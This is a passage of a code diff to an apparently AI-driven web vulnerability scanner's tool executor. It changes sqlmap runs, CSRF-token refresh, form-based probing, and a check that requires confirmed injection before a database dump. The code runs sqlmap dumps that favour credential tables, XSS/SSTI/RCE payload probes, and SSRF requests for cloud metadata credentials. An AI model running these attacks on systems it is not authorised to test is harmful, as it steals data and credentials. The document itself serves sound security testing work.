@@ -1270,7 +1270,9 @@ class ToolExecutor:
         url = self._validate_url(args.get("url", ""), require_params=True)
         if not url:
             return False, "ERROR: Invalid URL or missing ?param=value. Use sqlmap_forms instead."
-        if self._already_tested("sqlmap_url", url, args.get("param", "")):
+        requested_param = str(args.get("param") or "")
+        proof_key = ("GET", url, "", requested_param)
+        if self._already_tested("sqlmap_url", url, requested_param):
             return True, ("[*] sqlmap_url SKIPPED — this endpoint/param was already sqlmap-tested this "
                           "session. sqlmap is heavy (minutes/run); re-running wastes the scan. Move to a "
                           "DIFFERENT endpoint/param, or use the fast native sqli_test for a quick re-check.")
@@ -1289,11 +1291,13 @@ class ToolExecutor:
         # level-1 pass, and focus sqlmap on the proven param + technique so it doesn't give up at
         # default settings (the "not injectable" miss seen on testasp showforum/showthread).
         _hint = self._sqlmap_confirmed_hint(url)
+        if requested_param and _hint and _hint.get("param") != requested_param:
+            _hint = None
         # If the proven param isn't in this URL, ADD it so sqlmap actually tests the confirmed param
         # instead of skipping ("...parameters are not present within the given request data").
         if _hint and _hint.get("absent") and _hint.get("param") and re.match(r"^[\w.\[\]-]{1,64}$", _hint["param"]):
             url = f"{url}{'&' if '?' in url else '?'}{_hint['param']}=1"
-        _conf_flags = self._sqlmap_confirmed_flags(_hint)
+        _conf_flags = self._sqlmap_confirmed_flags(_hint or {"param": requested_param})
         if _hint:
             eff_level, eff_risk, eff_timeout = max(level, 4), max(risk, 2), 300
         elif probe_verdict == "clean":
@@ -1305,10 +1309,10 @@ class ToolExecutor:
         # and orphaning the process. Combined with the SSH executor's partial-output drain, an
         # injection confirmed early is no longer lost when sqlmap overruns on a WAF'd target.
         kali_to = max(60, eff_timeout - 15)
-        out, err, code = self._ssh(
+        command = (
             f"timeout {kali_to} sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --level={eff_level} --risk={eff_risk} "
-            f"{_conf_flags} --batch --random-agent --threads=5 --timeout=15 {tamper_flag} 2>/dev/null",
-            timeout=eff_timeout)
+            f"{_conf_flags} --batch --random-agent --threads=5 --timeout=15 {tamper_flag} 2>/dev/null")
+        out, err, code = self._run_sqlmap_confirmation(command, eff_timeout)
         _cn = f"[fed web_audit-confirmed param '{_hint.get('param')}' -> {_conf_flags}] " if _hint else ""
         result = f"{_cn}[sqli_probe:{probe_verdict}] {probe_ev}\n" + self._truncate(out or err)
         # Determine success: sqlmap found injection vs just ran without results.
@@ -1327,6 +1331,10 @@ class ToolExecutor:
             result, re.IGNORECASE
         ))
         success = found_injection and not (not_injectable and not found_injection)
+        if success:
+            proofs = getattr(self, "_sqlmap_proofs", {})
+            proofs[proof_key] = result
+            self._sqlmap_proofs = proofs
         return success, result
 
     def _tool_sqlmap_forms(self, args: dict) -> tuple[bool, str]:
@@ -1343,10 +1351,27 @@ class ToolExecutor:
         if not url:
             return False, "ERROR: Invalid URL"
         data = args.get("data", "")
-        out, err, code = self._ssh(
-            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --data={self._sanitize_shell_arg(data)} --batch --random-agent --level=3 --risk=2 --threads=5 --timeout=15 2>/dev/null",
-            timeout=600)
-        return True, self._truncate(out or err)
+        csrf_flags = self._sqlmap_csrf_flags(args, data)
+        param_flag = " -p " + self._sanitize_shell_arg(str(args["param"])) if args.get("param") else ""
+        out, err, code = self._run_sqlmap_confirmation(
+            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{param_flag}{csrf_flags} --data={self._sanitize_shell_arg(data)} --batch --random-agent --level=3 --risk=2 --threads=5 --timeout=15 2>/dev/null",
+            600)
+        result = self._truncate(out or err)
+        confirmed = bool(re.search(r"is vulnerable|identified the following injection|resumed the following injection|parameter .+ is .+ injectable|Parameter:\s*'?\w+'?\s*\((?:GET|POST|COOKIE|URI)", result, re.I))
+        if confirmed:
+            proofs = getattr(self, "_sqlmap_proofs", {})
+            proofs[("POST", url, str(data), str(args.get("param") or ""))] = result
+            self._sqlmap_proofs = proofs
+        return confirmed, result
+
+    def _run_sqlmap_confirmation(self, command: str, timeout: int):
+        """Retry an interrupted connection once, preserving any partial proof."""
+        out, err, code = self._ssh(command, timeout=timeout)
+        text = f"{out or ''}\n{err or ''}"
+        if (re.search(r"connection refused|unable to connect|connection reset|connection timed out", text, re.I)
+                and not re.search(r"(?m)^\s*Parameter:|identified the following injection", text, re.I)):
+            return self._ssh(command, timeout=timeout)
+        return out, err, code
 
     def _tool_sqlmap_dump(self, args: dict) -> tuple[bool, str]:
         url = self._validate_url(args.get("url", ""))
@@ -1354,40 +1379,64 @@ class ToolExecutor:
             return False, "ERROR: Invalid URL"
         table = args.get("table", "")
         db = args.get("db", "")
+        method = str(args.get("method", "GET")).upper()
+        post_body = str(args.get("data", "")) if method == "POST" else ""
         # HARD dedup guard: each sqlmap_dump internally fires up to ~6 sqlmap runs, each up to
         # 300s. Enforce one dump per URL/param-set/db/table in code (the LLM ignores the prompt).
         try:
             _p = urlparse(url)
             _pnames = ",".join(sorted(k for k in parse_qs(_p.query))) if _p.query else ""
-            dump_key = f"{_p.scheme}://{_p.netloc}{_p.path}?{_pnames}|db={db}|t={table}"
+            dump_key = (method, _p.scheme, _p.netloc, _p.path, _pnames, post_body,
+                        str(args.get("param", "")), db, table)
         except Exception:
-            dump_key = f"{url}|db={db}|t={table}"
+            dump_key = (method, url, post_body, str(args.get("param", "")), db, table)
         if dump_key in self._dumped_urls:
             return True, (f"[*] sqlmap_dump SKIPPED — this URL/param-set was already dumped this "
                           f"session ({url}). Re-dumping wastes ~minutes for no new data; use the "
                           f"earlier dump output, or target a DIFFERENT db/table/URL.")
+        # A successful dispatch is not proof: skipped/negative sqlmap runs also
+        # return observations. Require explicit injection evidence before extraction.
+        confirm_tool = self._tool_sqlmap_post if str(args.get("method", "GET")).upper() == "POST" else self._tool_sqlmap_url
+        # Reuse evidence already returned by the confirming tool in this session.
+        confirmation_args = dict(args)
+        confirmation_args.pop("table", None)
+        confirmation_args.pop("db", None)
+        requested_param = str(args.get("param") or "")
+        proof = getattr(self, "_sqlmap_proofs", {}).get((method, url, post_body, requested_param), "")
+        confirmed = bool(proof)
+        if not confirmed:
+            confirmed, proof = confirm_tool(confirmation_args)
+        if not confirmed or not re.search(
+                r"is vulnerable|identified the following injection|resumed the following injection|"
+                r"parameter .+ is .+ injectable|Parameter:\s*'?\w+'?\s*\((?:GET|POST|COOKIE|URI)", proof, re.I):
+            return False, "Dump blocked: no confirmed SQL injection.\n" + proof
         self._dumped_urls.add(dump_key)
         # If web_audit already CONFIRMED the SQLi here, feed sqlmap the proven param/technique + a
         # higher level so the --dbs step can actually FIND the injection (at default level/risk it
         # said "not injectable" on a param we had verified, e.g. testasp showforum.asp?id).
-        _hint = self._sqlmap_confirmed_hint(url)
+        _hint = self._sqlmap_confirmed_hint(url) if method == "GET" else None
+        if requested_param and _hint and _hint.get("param") != requested_param:
+            _hint = None
         if _hint and _hint.get("absent") and _hint.get("param") and re.match(r"^[\w.\[\]-]{1,64}$", _hint["param"]):
             url = f"{url}{'&' if '?' in url else '?'}{_hint['param']}=1"
-        _cf = self._sqlmap_confirmed_flags(_hint)
+        _cf = self._sqlmap_confirmed_flags(_hint or {"param": requested_param})
         _lvl = "--level=5 --risk=3 " if _hint else ""
+        _post_flags = (" --data=" + self._sanitize_shell_arg(post_body)) if method == "POST" else ""
+        if method == "POST":
+            _post_flags += self._sqlmap_csrf_flags(args, post_body)
         # Phase 1: List databases
         out_dbs, err_dbs, _ = self._ssh(
-            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} {_cf} {_lvl}--batch --random-agent --dbs --timeout=15 2>/dev/null",
+            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} {_lvl}--batch --random-agent --dbs --timeout=15 2>/dev/null",
             timeout=int(os.getenv("SQLMAP_DBS_TIMEOUT_S", "240")))   # 120s wasn't enough to FIND the injection at level 5
         result = (out_dbs or err_dbs or "")
         # Phase 2: If table specified, dump it; otherwise try to find users/credentials
         if table and db:
             out_dump, err_dump, _ = self._ssh(
-                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(db)} -T {self._sanitize_shell_arg(table)} --dump --timeout=15 2>/dev/null", timeout=300)
+                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} --batch --random-agent -D {self._sanitize_shell_arg(db)} -T {self._sanitize_shell_arg(table)} --dump --timeout=15 2>/dev/null", timeout=300)
             result += "\n--- TABLE DUMP ---\n" + (out_dump or err_dump or "")
         elif db:
             out_tables, err_tables, _ = self._ssh(
-                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(db)} --tables --timeout=15 2>/dev/null", timeout=120)
+                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} --batch --random-agent -D {self._sanitize_shell_arg(db)} --tables --timeout=15 2>/dev/null", timeout=120)
             result += "\n--- TABLES ---\n" + (out_tables or err_tables or "")
         else:
             # #11: auto-discover using the REAL databases sqlmap just enumerated (not a
@@ -1405,12 +1454,12 @@ class ToolExecutor:
             if not dbs:
                 # No user DBs parsed — fall back to whatever the app is currently using.
                 out_cur, _e, _c = self._ssh(
-                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent --current-db --timeout=15 2>/dev/null", timeout=90)
+                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} --batch --random-agent --current-db --timeout=15 2>/dev/null", timeout=90)
                 result += "\n--- CURRENT DB ---\n" + (out_cur or "")
                 dbs = re.findall(r"current database:\s*'?([A-Za-z0-9_$]+)'?", out_cur or "", re.IGNORECASE)
             for cand in dbs[:3]:  # bound the work to the first few real databases
                 out_tables, err_tables, _ = self._ssh(
-                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(cand)} --tables --timeout=15 2>/dev/null", timeout=120)
+                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} --batch --random-agent -D {self._sanitize_shell_arg(cand)} --tables --timeout=15 2>/dev/null", timeout=120)
                 tables_result = out_tables or err_tables or ""
                 result += f"\n--- TABLES in {cand} ---\n" + tables_result
                 # Prefer a credentials-bearing table; else the first listed table (prove impact).
@@ -1422,7 +1471,7 @@ class ToolExecutor:
                     target_table = tnames[0] if tnames else None
                 if target_table:
                     out_creds, err_creds, _ = self._ssh(
-                        f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(cand)} "
+                        f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()}{_post_flags} {_cf} --batch --random-agent -D {self._sanitize_shell_arg(cand)} "
                         f"-T {self._sanitize_shell_arg(target_table)} --dump --timeout=15 2>/dev/null", timeout=300)
                     result += f"\n--- DUMP {cand}.{target_table} ---\n" + (out_creds or err_creds or "")
                     break
@@ -3435,7 +3484,7 @@ class ToolExecutor:
             return False, "ERROR: nosqli_test needs a parameter (?param=value or param=...)."
 
         # Baseline (benign value) — capture status + body.
-        b_out, b_err, _ = self._curl(self._inject_get(base, param, bval),
+        b_out, b_err, _ = self._form_probe_curl(args, self._inject_get(base, param, bval),
                                      include_response_headers=True, follow=False, timeout=15)
         b_resp = b_out or b_err or ""
         bm = re.search(r'http/\d(?:\.\d)?\s+(\d{3})', b_resp, re.I)
@@ -3462,7 +3511,7 @@ class ToolExecutor:
                            # real param, so a non-Mongo app may just return a default listing); require
                            # >=2 operators to reproduce before reporting, and never as high severity.
         for k, v in operator_variants:
-            out, err, _ = self._curl(_op_url(k, v), include_response_headers=True, follow=False, timeout=15)
+            out, err, _ = self._form_probe_curl(args, _op_url(k, v), include_response_headers=True, follow=False, timeout=15)
             resp = out or err or ""
             m = re.search(r'http/\d(?:\.\d)?\s+(\d{3})', resp, re.I)
             status = m.group(1) if m else "0"
@@ -3633,7 +3682,8 @@ class ToolExecutor:
 
         def _post_body(payload: str) -> str:
             # Keep '%' unescaped so a pre-encoded "%0a" survives into the body; everything else quoted.
-            return f"{param}={_up.quote(payload, safe='%')}" + (f"&{extra_data}" if extra_data else "")
+            body = f"{param}={_up.quote(payload, safe='%')}" + (f"&{extra_data}" if extra_data else "")
+            return self._refresh_native_form(args, body)
 
         def timed(payload: str) -> float:
             if is_post:
@@ -4167,18 +4217,37 @@ class ToolExecutor:
         import urllib.parse as _up
         extra, seen = [], set()
 
-        def _add(method: str, u: str, body: str = "", ctype: str = ""):
+        def _add(method: str, u: str, body: str = "", ctype: str = "", file_fields=(), form_source=""):
             if not u or not str(u).startswith("http"):
                 return
             u = str(u).split("#")[0]
-            key = (method, u, bool(body))
+            if body and ctype == "json":
+                try:
+                    shape = tuple(sorted(path for path, _ in _json_leaves(json.loads(body))))
+                except (TypeError, ValueError, RecursionError):
+                    return
+            else:
+                shape = tuple(sorted(k for k, _ in _up.parse_qsl(body, keep_blank_values=True)))
+            key = (method, u, ctype, shape, tuple(file_fields))
             if key in seen or len(extra) >= 150:
                 return
             seen.add(key)
             extra.append({"method": method, "url": u, "body": body or "",
                           "content_type": ctype, "headers": dict(headers or {})})
+            if file_fields:
+                extra[-1]["file_fields"] = list(file_fields)
+            if form_source:
+                extra[-1]["form_source"] = form_source
 
-        def _ctype_of(pd: str) -> str:
+        from agenticscanner.scanners.web_audit import _json_leaves
+
+        def _ctype_of(pd: str, media: str) -> str:
+            if media == "application/json" or media.endswith("+json"):
+                return "json"
+            if media == "application/x-www-form-urlencoded":
+                return "form"
+            if media:
+                return ""
             s = (pd or "").lstrip()
             if s[:1] in "{[":
                 return "json"
@@ -4187,9 +4256,14 @@ class ToolExecutor:
         # richest source first: raw intercepted XHR/fetch (carries the POST body + content-type)
         for c in (raw_api_calls or []):
             pd = c.get("post_data") or ""
-            _add((c.get("method") or "GET").upper(), c.get("url", ""), pd, _ctype_of(pd))
+            media = next((str(v).split(";", 1)[0].strip().lower()
+                          for k, v in (c.get("headers") or {}).items() if k.lower() == "content-type"), "")
+            kind = _ctype_of(pd, media)
+            if pd and not kind:
+                continue
+            _add((c.get("method") or "GET").upper(), c.get("url", ""), pd, kind)
 
-        for src in (page_result or {}, spa_result or {}):
+        for src in [page_result or {}, spa_result or {}, *((spa_result or {}).get("pages") or [])]:
             # categorized api endpoints (url+method, body dropped by categorization) — both key spellings
             for c in (src.get("api_endpoints") or []) + (src.get("api_calls") or []):
                 _add((c.get("method") or "GET").upper(), c.get("url", ""), "", "")
@@ -4197,15 +4271,17 @@ class ToolExecutor:
             for u in (src.get("links") or [])[:60]:
                 _add("GET", u)
             for f in (src.get("forms") or []):
-                act = f.get("action") or ""
+                act = _up.urljoin(src.get("url") or "", f.get("action") or src.get("url") or "")
                 m = (f.get("method") or "GET").upper()
-                inputs = {i.get("name"): (i.get("value") or "test")
-                          for i in (f.get("inputs") or []) if i.get("name")}
+                inputs = [(i["name"], i.get("value", ""))
+                          for i in (f.get("inputs") or []) if i.get("name")]
                 if m == "POST":
-                    _add("POST", act, _up.urlencode(inputs), "form")
+                    kind = "multipart" if f.get("enctype") == "multipart/form-data" else "form"
+                    fields = (f.get("file_fields") or ()) if kind == "multipart" else ()
+                    _add("POST", act, _up.urlencode(inputs), kind, fields, src.get("url") or "")
                 elif inputs:
                     p = _up.urlparse(act)
-                    merged = _up.parse_qsl(p.query, keep_blank_values=True) + list(inputs.items())
+                    merged = _up.parse_qsl(p.query, keep_blank_values=True) + inputs
                     _add("GET", p._replace(query=_up.urlencode(merged)).geturl())
             for u in (src.get("unique_endpoints") or [])[:40]:
                 _add("GET", u)
@@ -4308,14 +4384,14 @@ class ToolExecutor:
         # hosts. Keep only the target host (or whatever the scope manager allows).
         import urllib.parse as _up
         _bhost = _up.urlparse(base).netloc
-        _scope = getattr(self, "_scope", None)
+        _scope = getattr(self, "_scope_manager", None)
         def _in_scope(u: str) -> bool:
             try:
                 h = _up.urlparse(u).netloc
-                if not h or h == _bhost:
-                    return True
                 if _scope is not None:
                     return bool(_scope.is_in_scope(u))
+                if not h or h == _bhost:
+                    return True
                 return False
             except Exception:
                 return False
@@ -4327,10 +4403,25 @@ class ToolExecutor:
             if purl and purl not in eng.kb.urls_discovered:
                 eng.kb.urls_discovered.append(purl)
             for f in (p.get("forms") or []):
-                action = (f.get("action") or purl).split("#")[0]
+                action = _up.urljoin(purl or base, f.get("action") or purl).split("#")[0]
                 if action and not _in_scope(action):
                     continue
                 method = (f.get("method") or "GET").upper()
+                if method == "POST" and f.get("enctype") == "multipart/form-data":
+                    # The deterministic web auditor handles multipart fields.
+                    # The native form planner currently sends URL-encoded bodies.
+                    continue
+                # Preserve values including hidden CSRF fields for later POST routing.
+                forms = getattr(eng, "_coverage_forms", {})
+                forms[(method, action)] = {
+                    inp["name"]: str(inp.get("value") or "")
+                    for inp in (f.get("inputs") or []) if inp.get("name")
+                }
+                eng._coverage_forms = forms
+                if method == "POST" and purl:
+                    sources = getattr(eng, "_coverage_form_sources", {})
+                    sources[action] = purl
+                    eng._coverage_form_sources = sources
                 for inp in (f.get("inputs") or []):
                     nm = inp.get("name")
                     if not nm or nm.lower() in _SKIP:
@@ -4574,6 +4665,86 @@ class ToolExecutor:
             lines.extend(f"  {u}" for u in param_urls[:20])
         return "\n".join(lines)
 
+    def _form_probe_curl(self, args: dict, url: str, **kwargs):
+        """Route query-shaped probes through the captured form without changing encoding.
+
+        Only the selected field moves into the body; original URL query fields remain
+        in the URL. Baselines use the captured value and companions retain duplicates.
+        """
+        if str(args.get("method", "GET")).upper() != "POST":
+            return self._curl(url, **kwargs)
+        from urllib.parse import urlsplit, unquote_plus, quote
+        original = str(args.get("url", ""))
+        if urlsplit(url)[:2] != urlsplit(original)[:2] or urlsplit(url).path != urlsplit(original).path:
+            return self._curl(url, **kwargs)
+        param = str(args.get("param", ""))
+        if not param:
+            raise ValueError("POST parameter probe requires param")
+        # Preserve explicit non-form operations (e.g. SSRF's PUT probe).
+        if kwargs.get("method") not in (None, "GET", "POST"):
+            return self._curl(url, **kwargs)
+        data = str(args.get("data", ""))
+        supplied = str(kwargs.pop("data", "") or "")
+        values = [part for part in urlsplit(url).query.split("&")
+                  if unquote_plus(part.split("=", 1)[0]) == param or
+                  unquote_plus(part.split("=", 1)[0]).startswith(param + "[")]
+        explicit = [part for part in supplied.split("&")
+                    if unquote_plus(part.split("=", 1)[0]) == param]
+        companions = [part for part in data.split("&") if part and
+                      unquote_plus(part.split("=", 1)[0]) != param]
+        baseline = [part for part in data.split("&")
+                    if unquote_plus(part.split("=", 1)[0]) == param]
+        field = explicit or values or baseline or [quote(param, safe="") + "=1"]
+        kwargs["method"] = "POST"
+        kwargs["data"] = self._refresh_native_form(args, "&".join(companions + field))
+        return self._curl(original, **kwargs)
+
+    def _native_form_tokens(self, args: dict, body: str) -> tuple[str, list[str]]:
+        from urllib.parse import parse_qsl, urlsplit
+        from agenticscanner.scanners.web_audit import SKIP_FIELDS
+
+        source = str(args.get("form_source") or "")
+        names = list(dict.fromkeys(name for name, _ in parse_qsl(body, keep_blank_values=True)
+                                   if name.lower() in SKIP_FIELDS))
+        if not source or not names:
+            return "", []
+        target = str(args.get("url") or "")
+        if (not self._validate_url(source) or urlsplit(source)[:2] != urlsplit(target)[:2]
+                or self._check_scope({"url": source})):
+            raise ValueError("Protected form source is outside the request scope")
+        return source, names
+
+    def _refresh_native_form(self, args: dict, body: str) -> str:
+        from urllib.parse import parse_qsl, quote_plus, unquote_plus, urlsplit
+        from agenticscanner.scanners.web_audit import parse_links_and_forms
+
+        source, tokens = self._native_form_tokens(args, body)
+        if not source:
+            return body
+        page, _, status = self._curl(source, follow=False, include_response_headers=False)
+        _, forms = parse_links_and_forms(source, page or "")
+        target = urlsplit(args["url"])[:3]
+        matches = []
+        for form in forms:
+            if form.method != "POST" or form.content_type != "form" or urlsplit(form.url)[:3] != target:
+                continue
+            fields = dict(parse_qsl(form.body or "", keep_blank_values=True))
+            if all(fields.get(name) for name in tokens):
+                matches.append(fields)
+        if status != 0 or len(matches) != 1:
+            raise ValueError("Could not refresh protected form fields")
+        fresh = matches[0]
+        return "&".join(part.split("=", 1)[0] + "=" + quote_plus(fresh[name]) if name in tokens else part
+                        for part in body.split("&") for name in [unquote_plus(part.split("=", 1)[0])])
+
+    def _sqlmap_csrf_flags(self, args: dict, body: str) -> str:
+        source, names = self._native_form_tokens(args, body)
+        names = [name for name in names if not name.lower().startswith(("__viewstate", "__event"))]
+        if not source or not names:
+            return ""
+        return (f" --csrf-token={self._sanitize_shell_arg(names[0])}"
+                f" --csrf-url={self._sanitize_shell_arg(source)}")
+
     def _tool_xss_test(self, args: dict) -> tuple[bool, str]:
         url = self._validate_url(args.get("url", ""))
         if not url:
@@ -4583,7 +4754,8 @@ class ToolExecutor:
         import urllib.parse
         # Context-aware first pass: detect where the parameter is reflected and try
         # breakout payloads matched to that exact context before the generic list.
-        ctx_payloads, contexts = self._xss_context_payloads(url, param) if param else ([], set())
+        ctx_payloads, contexts = (self._xss_context_payloads(url, param)
+                                 if param and str(args.get("method", "GET")).upper() != "POST" else ([], set()))
         # Comprehensive XSS payload list for bug bounty
         payloads = [
             '<script>alert(1)</script>',
@@ -4621,10 +4793,10 @@ class ToolExecutor:
             injected = mark + payload
             if method == "GET":
                 turl = self._set_url_param(url, param, urllib.parse.quote(injected, safe=""), encode=False)
-                out, _, _ = self._curl(turl, include_response_headers=True, follow=False, timeout=15)
+                out, _, _ = self._form_probe_curl(args, turl, include_response_headers=True, follow=False, timeout=15)
             else:
                 data = f"{param}={urllib.parse.quote(injected)}"
-                out, _, _ = self._curl(url, method="POST", data=data,
+                out, _, _ = self._form_probe_curl(args, url, method="POST", data=data,
                                        include_response_headers=True, follow=False, timeout=15)
             resp = out or ""
             parts = resp.split("\r\n\r\n", 1)
@@ -4677,7 +4849,7 @@ class ToolExecutor:
         for payload, expected in ssti_tests:
             encoded = urllib.parse.quote(payload, safe="")
             test_url = self._set_url_param(url, param, encoded, encode=False)
-            out, err, code = self._curl(test_url, include_response_headers=False, follow=False, timeout=10)
+            out, err, code = self._form_probe_curl(args, test_url, include_response_headers=False, follow=False, timeout=10)
             body = out or ""
             if expected in body and "1337*7331" not in body and payload not in body:
                 return True, self._truncate(f"[!!!] SSTI DETECTED via XSS test! {payload}={expected}\nURL: {test_url}")
@@ -4728,7 +4900,7 @@ class ToolExecutor:
         # Baseline (un-injected) page — every content signature below must be ABSENT here, so a
         # help/docs/CTF-hint page that already shows /etc/passwd-like text cannot raise a false
         # positive. The old version never fetched a baseline.
-        _bl_out, _, _ = self._curl(url, include_response_headers=False, follow=False, timeout=15)
+        _bl_out, _, _ = self._form_probe_curl(args, url, include_response_headers=False, follow=False, timeout=15)
         baseline = _bl_out or ""
         base_low = baseline.lower()
         passwd_in_base = any(ind in baseline for ind in lfi_strong)
@@ -4741,7 +4913,7 @@ class ToolExecutor:
             pre_encoded = ("%" in p) or ("\x00" in p)
             val = p.replace("\x00", "%00")
             turl = self._set_url_param(url, param, val, encode=not pre_encoded)
-            out, err, _ = self._curl(turl, include_response_headers=False, follow=False, timeout=20)
+            out, err, _ = self._form_probe_curl(args, turl, include_response_headers=False, follow=False, timeout=20)
             return out or err or ""
 
         def _b64_source_leak(body: str, needles: tuple) -> str:
@@ -4816,7 +4988,7 @@ class ToolExecutor:
             if callback_url:
                 encoded = urllib.parse.quote(callback_url, safe="")
                 test_url = self._set_url_param(url, param, encoded, encode=False)
-                self._curl(test_url, include_response_headers=False, follow=False, timeout=15)
+                self._form_probe_curl(args, test_url, include_response_headers=False, follow=False, timeout=15)
                 # Check for OOB interaction
                 import time as _t
                 _t.sleep(5)
@@ -4831,7 +5003,7 @@ class ToolExecutor:
         
         # Baseline (un-injected) page — every in-band oracle below requires its signature to be
         # ABSENT here, so a page that naturally contains a token can't raise a false positive.
-        _nb_out, _, _ = self._curl(url, include_response_headers=False, follow=False, timeout=15)
+        _nb_out, _, _ = self._form_probe_curl(args, url, include_response_headers=False, follow=False, timeout=15)
         normal_body = (_nb_out or "").lower()
 
         def _strip_payload(body: str, *forms: str) -> str:
@@ -4858,7 +5030,7 @@ class ToolExecutor:
             encoded = urllib.parse.quote(payload_url, safe="")
             test_url = self._set_url_param(url, param, encoded, encode=False)
             header_flag = f"-H '{extra_header}'" if extra_header else ""
-            out, err, code = self._curl(test_url, extra=header_flag, include_response_headers=False, follow=False, timeout=15)
+            out, err, code = self._form_probe_curl(args, test_url, extra=header_flag, include_response_headers=False, follow=False, timeout=15)
             body = out or err or ""
             hay = _strip_payload(body, payload_url)
             # strong, metadata-specific tokens: require >=2 present now AND absent from the baseline
@@ -4876,7 +5048,7 @@ class ToolExecutor:
         encoded_token_url = urllib.parse.quote(imdsv2_token_url, safe="")
         token_test = self._set_url_param(url, param, encoded_token_url, encode=False)
         # IMDSv2 needs PUT method with TTL header - test if app forwards PUT
-        out_t, _, _ = self._curl(
+        out_t, _, _ = self._form_probe_curl(args,
             token_test, method="PUT",
             headers={"X-aws-ec2-metadata-token-ttl-seconds": "21600"},
             include_response_headers=False, follow=False, timeout=15)
@@ -4894,7 +5066,7 @@ class ToolExecutor:
                               "/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance"]:
                 meta_url = urllib.parse.quote(f"http://169.254.169.254{meta_path}", safe="")
                 meta_test = self._set_url_param(url, param, meta_url, encode=False)
-                out_m, _, _ = self._curl(
+                out_m, _, _ = self._form_probe_curl(args,
                     meta_test, headers={"X-aws-ec2-metadata-token": token},
                     include_response_headers=False, follow=False, timeout=15)
                 body_m = out_m or ""
@@ -4924,7 +5096,7 @@ class ToolExecutor:
         for payload_url, indicators in internal_payloads:
             encoded = urllib.parse.quote(payload_url, safe="")
             test_url = self._set_url_param(url, param, encoded, encode=False)
-            out, err, code = self._curl(test_url, include_response_headers=False, follow=False, timeout=15)
+            out, err, code = self._form_probe_curl(args, test_url, include_response_headers=False, follow=False, timeout=15)
             body = out or err or ""
             hay = _strip_payload(body, payload_url)
             hit = next((ind for ind in indicators if ind in hay and ind not in normal_body), None)
@@ -4951,7 +5123,7 @@ class ToolExecutor:
             encoded = urllib.parse.quote(payload_url, safe="")
             test_url = self._set_url_param(url, param, encoded, encode=False)
             extra_h = "-H 'Metadata-Flavor: Google'" if "google" in h else ""
-            out, _, _ = self._curl(test_url, extra=extra_h, include_response_headers=False,
+            out, _, _ = self._form_probe_curl(args, test_url, extra=extra_h, include_response_headers=False,
                                    follow=False, timeout=12)
             body = out or ""
             hay = _strip_payload(body, payload_url)
@@ -4994,7 +5166,7 @@ class ToolExecutor:
             (f"%{{{a1}*{b1}}}", p1, f"{a1}*{b1}"),        # OGNL / Struts2
             (f"{{{{{a2}*{b2}}}}}", p2, f"{a2}*{b2}"),     # cross-verify (different product)
         ]
-        base_out, _, _ = self._curl(url, include_response_headers=False, follow=False, timeout=15)
+        base_out, _, _ = self._form_probe_curl(args, url, include_response_headers=False, follow=False, timeout=15)
         baseline = base_out or ""
         confirmed = []
         for expression, expected, raw_math in ssti_tests:
@@ -5002,7 +5174,7 @@ class ToolExecutor:
                 continue
             encoded = urllib.parse.quote(expression, safe="")
             test_url = self._set_url_param(url, param, encoded, encode=False)
-            out, err, code = self._curl(test_url, include_response_headers=False, follow=False, timeout=15)
+            out, err, code = self._form_probe_curl(args, test_url, include_response_headers=False, follow=False, timeout=15)
             body = out or ""
             # The EVALUATED product must appear, while NEITHER the literal template NOR the raw
             # `a*b` arithmetic is what we matched — only a real template evaluation counts.
@@ -5035,7 +5207,7 @@ class ToolExecutor:
         for pl in rce_payloads:
             enc = urllib.parse.quote(pl, safe="")
             test_url = self._set_url_param(url, param, enc, encode=False)
-            out, _, _ = self._curl(test_url, include_response_headers=False, follow=False, timeout=15)
+            out, _, _ = self._form_probe_curl(args, test_url, include_response_headers=False, follow=False, timeout=15)
             body = out or ""
             if can in body and f"echo {can}" not in body:
                 return True, self._truncate(
@@ -5060,7 +5232,7 @@ class ToolExecutor:
             for fb in ("{{7*7}}", "${7*7}", "#{7*7}", "<%= 7*7 %>", "%{7*7}"):
                 enc = urllib.parse.quote(fb, safe="")
                 turl = self._set_url_param(url, param, enc, encode=False)
-                out, _, _ = self._curl(turl, include_response_headers=False, follow=False, timeout=15)
+                out, _, _ = self._form_probe_curl(args, turl, include_response_headers=False, follow=False, timeout=15)
                 b = out or ""
                 if "49" in b and fb not in b and "7*7" not in b:
                     return True, self._truncate(
@@ -5247,7 +5419,7 @@ class ToolExecutor:
         for payload in payloads:
             encoded = urllib.parse.quote(payload, safe='')
             test_url = self._set_url_param(url, param, encoded, encode=False)
-            out, err, code = self._curl(
+            out, err, code = self._form_probe_curl(args,
                 test_url, include_response_headers=True, follow=False,
                 extra="--max-redirs 0", timeout=15)
             resp = out or err or ""
@@ -5568,7 +5740,7 @@ class ToolExecutor:
                 test_url = f"{url.rstrip('/')}/{safe_payload}"
             # head=True → response headers only, so a canary here proves header injection
             # (not mere body reflection). Auth-aware via _curl.
-            out, err, _ = self._curl(test_url, head=True, timeout=15)
+            out, err, _ = self._form_probe_curl(args, test_url, head=True, timeout=15)
             head_block = (out or err or "")
             low = head_block.lower()
             if f"{hdr_name}: injected" in low:
@@ -5817,7 +5989,20 @@ class ToolExecutor:
                 "content_type": content_type,
